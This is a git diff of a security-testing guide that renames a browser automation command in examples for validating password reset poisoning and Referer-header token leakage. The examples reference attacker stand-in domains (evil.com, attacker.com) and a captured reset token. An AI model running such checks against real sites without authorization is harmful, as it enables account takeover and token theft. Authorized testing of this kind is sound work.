@@ -127,13 +127,13 @@ Before confirming exploitability, use the browser to validate in a real browser 
 
 ```bash
 # Demo password reset poisoning: navigate to reset link from poisoned Host header
-swarm-browser "Go to https://target.com/reset?token=CAPTURED_TOKEN and verify the attacker-controlled domain (evil.com) appears in the page or redirect chain"
+openswarm-browser "Go to https://target.com/reset?token=CAPTURED_TOKEN and verify the attacker-controlled domain (evil.com) appears in the page or redirect chain"
 
 # Verify token leakage via referrer headers
-swarm-browser "Start at https://target.com, navigate to https://attacker.com, and check if sensitive tokens appear in the Referer header via browser devtools"
+openswarm-browser "Start at https://target.com, navigate to https://attacker.com, and check if sensitive tokens appear in the Referer header via browser devtools"
 
 # Direct extraction (no API key needed)
-swarm-browser extract <url> "<js_expression>"
+openswarm-browser extract <url> "<js_expression>"
 ```
 
 Use direct `navigate`/`extract` commands when no AI agent is needed. Use the AI Agent (requires API key) for autonomous multi-step validation.
